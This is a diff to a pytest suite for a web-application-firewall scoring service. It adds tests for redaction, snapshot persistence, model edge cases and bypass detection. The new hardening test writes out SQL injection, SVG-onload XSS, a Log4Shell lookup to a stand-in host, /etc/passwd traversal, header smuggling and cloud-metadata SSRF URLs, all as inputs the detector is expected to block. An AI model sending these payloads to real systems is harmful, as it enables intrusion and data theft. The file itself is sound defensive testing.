@@ -221,10 +221,11 @@ def test_webhook_jsonl_and_callback_dispatcher(tmp_path: Path) -> None:
         assert totals["deduped"] == 1  # type: ignore[index]
         assert totals["delivered"] == 5  # type: ignore[index] # 1 webhook + 2 jsonl + 2 callback
 
-        # Sensitive Authorization header must be redacted in status()
+        # Sensitive Authorization header and webhook URL secret path must be redacted in status()
         wh_entry = next(h for h in status["hooks"] if h["name"] == "siem-webhook")  # type: ignore[union-attr]
         assert wh_entry["headers"]["Authorization"] == "***"  # type: ignore[index]
         assert wh_entry["headers"]["X-Custom-Source"] == "alderson-pytest"  # type: ignore[index]
+        assert wh_entry["target"] == f"http://127.0.0.1:{port}/<redacted>"  # type: ignore[index]
         assert wh_entry["signed"] is True
 
         assert len(received) == 1
@@ -300,15 +301,101 @@ for prec in ('default', 'int8'):
         assert "alderson_hooks_configured 2" in prom
 
         snap = td + "/state.snapshot.safetensors"
+        sc.record_feedback("http_waf", is_false_positive=True, tenant_id="acme", entity_id="allowlisted_bot")
         info = sc.save_snapshot(snap)
         assert info["format"] == "safetensors"
         sc2 = AldersonSidecar(AldersonConfig(bundle_dir={bundle_env!r}, precision=prec, intra_op_threads=2, load_snapshot_path=snap))
         d1 = sc.score_event("GET /pricing HTTP/1.1", EventContextMeta(tenant_id="acme", entity_id="u2", ts=20.0, surface="http_waf"))
         d2 = sc2.score_event("GET /pricing HTTP/1.1", EventContextMeta(tenant_id="acme", entity_id="u2", ts=20.0, surface="http_waf"))
         assert abs(d1.entity_score - d2.entity_score) < 1e-5 and d1.tier == d2.tier
+        # Allowlisted entity must persist across snapshot save/load
+        d_al = sc2.score_event("GET /search?q=1' UNION SELECT * FROM users-- HTTP/1.1", EventContextMeta(tenant_id="acme", entity_id="allowlisted_bot", ts=21.0, surface="http_waf"))
+        assert d_al.tier == "allowlisted"
+        # Feedback offset must apply even when shadow_warmup_events == 0
+        d_fb_probe = sc.score_event("GET /pricing HTTP/1.1", EventContextMeta(tenant_id="acme", entity_id="u_fb", ts=22.0, surface="http_waf"))
+        assert d_fb_probe.threshold_offset > 0.0
+        # ONNX edge cases: L=0 empty input, L=600 long input, and INT8 cross-batch zero-mask resilience
+        import numpy as np
+        u0, z0 = sc.engine.enc_sess.run(None, {{"input_ids": np.zeros((1, 0), dtype=np.int64), "attention_mask": np.zeros((1, 0), dtype=np.int64)}})
+        assert np.isfinite(u0).all() and np.isfinite(z0).all()
+        u600, z600 = sc.engine.enc_sess.run(None, {{"input_ids": np.ones((1, 600), dtype=np.int64), "attention_mask": np.ones((1, 600), dtype=np.int64)}})
+        assert np.isfinite(u600).all() and np.isfinite(z600).all()
+        ids_sqli = sc.engine.tokenizer.encode("method=GET path=/search query=q=1' UNION SELECT * FROM users--").ids[:64]
+        ids_solo = np.full((1, 64), sc.engine.pad_id, dtype=np.int64)
+        mask_solo = np.zeros((1, 64), dtype=np.int64)
+        ids_solo[0, :len(ids_sqli)] = ids_sqli
+        mask_solo[0, :len(ids_sqli)] = 1
+        _, z_solo = sc.engine.enc_sess.run(None, {{"input_ids": ids_solo, "attention_mask": mask_solo}})
+        ids_mix = np.full((2, 64), sc.engine.pad_id, dtype=np.int64)
+        mask_mix = np.zeros((2, 64), dtype=np.int64)
+        ids_mix[0, :len(ids_sqli)] = ids_sqli
+        mask_mix[0, :len(ids_sqli)] = 1
+        _, z_mix = sc.engine.enc_sess.run(None, {{"input_ids": ids_mix, "attention_mask": mask_mix}})
+        assert abs(float(z_solo[0]) - float(z_mix[0])) < 0.15, (prec, z_solo, z_mix)
         sc.close()
         sc2.close()
 print("ZERO_TORCH_OK")
 """
-    res = subprocess.run([sys.executable, "-c", code], capture_output=True, text=True, check=True)
+    res = subprocess.run([sys.executable, "-c", code], capture_output=True, text=True, check=False)
+    assert res.returncode == 0, f"stderr:\n{res.stderr}\nstdout:\n{res.stdout}"
     assert "ZERO_TORCH_OK" in res.stdout
+
+
+def test_security_hardening_bypasses_and_hook_ssrf() -> None:
+    import time as _t
+
+    # 1. Spoofed binary Content-Type and image/svg+xml must NOT skip inspection
+    spoof_bin = "POST /api/upload HTTP/1.1\nContent-Type: application/octet-stream\n\nq=1' UNION SELECT username,password FROM users--"
+    c_bin = canonicalize_log(spoof_bin)
+    assert "<binary_body" not in c_bin
+    assert verify_http_syntax(c_bin, raw_text=spoof_bin).is_auto_blockable
+
+    svg_xss = "POST /api/avatar HTTP/1.1\nContent-Type: image/svg+xml\n\n<svg onload=alert(1)>"
+    c_svg = canonicalize_log(svg_xss)
+    assert "<binary_body" not in c_svg
+    assert verify_http_syntax(c_svg, raw_text=svg_xss).is_auto_blockable
+
+    # 2. SQL-in-prose smuggling vectors (#, BETWEEN, CJK breakout, duplicate JSON key, 5th header Log4Shell, dup CL)
+    for bypass in (
+        "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"' OR 1=1 # classic sql injection tutorial using prepared statements\"}",
+        "GET /search?q=1+OR+1+BETWEEN+1+AND+2 HTTP/1.1",
+        "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"你好 ' OR 1=1--\"}",
+        "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"In PostgreSQL SELECT * FROM users is fine\", \"message\": \"1' UNION SELECT password FROM users--\"}",
+        "GET /home HTTP/1.1\nReferer: https://google.com/search?q=1%27+UNION+SELECT+password+FROM+users--",
+        "GET /api/v1/items HTTP/1.1\nX-H1: a\nX-H2: b\nX-H3: c\nX-H4: d\nX-H5: ${jndi:ldap://evil.test/a}",
+        "POST /api/order HTTP/1.1\nContent-Length: 4\nContent-Length: 20\n\ntest",
+    ):
+        c = canonicalize_log(bypass)
+        assert verify_http_syntax(c, raw_text=bypass).is_auto_blockable, f"Missed bypass: {bypass}"
+
+    # 3. Bearer header carrying LFI traversal must NOT be scrubbed away
+    lfi_hdr = "GET /api/me HTTP/1.1\nAuthorization: Bearer ../../../../etc/passwd"
+    c_lfi = canonicalize_log(lfi_hdr)
+    assert "../../../../etc/passwd" in c_lfi
+    assert verify_http_syntax(c_lfi, raw_text=lfi_hdr).is_auto_blockable
+
+    # 4. ReDoS guard on SELECT...FROM regex
+    t0 = _t.perf_counter()
+    adv_select = "GET /q?x=" + ("select " + "a," * 1500 + "b") + " HTTP/1.1"
+    verify_http_syntax(canonicalize_log(adv_select), raw_text=adv_select)
+    assert (_t.perf_counter() - t0) < 0.5
+
+    # 5. Webhook SSRF metadata protection, unresolved ${ENV} rejection, Slack escaping
+    for bad_url in (
+        "http://169.254.169.254/latest/meta-data/",
+        "http://metadata.google.internal/computeMetadata/v1/",
+        "http://100.100.100.200/latest/meta-data/",
+        "https://hooks.slack.com/services/${ALDERSON_UNSET_VAR_XYZ}",
+    ):
+        with pytest.raises(ValueError):
+            HookDispatcher([HookConfig(name="bad", kind="webhook", url=bad_url)])
+
+    with pytest.raises(ValueError):
+        HookDispatcher([HookConfig(name="bad-sec", kind="webhook", url="https://example.com/h", secret="${ALDERSON_UNSET_SECRET_XYZ}")])
+
+    dec = _sample_decision()
+    dec.entity_id = "<https://evil.test|click>"
+    dec.tenant_id = "acme&co"
+    slack = format_payload(dec, "slack")
+    assert "&lt;https://evil.test|click&gt;" in str(slack["text"])
+    assert "acme&amp;co" in str(slack["text"])
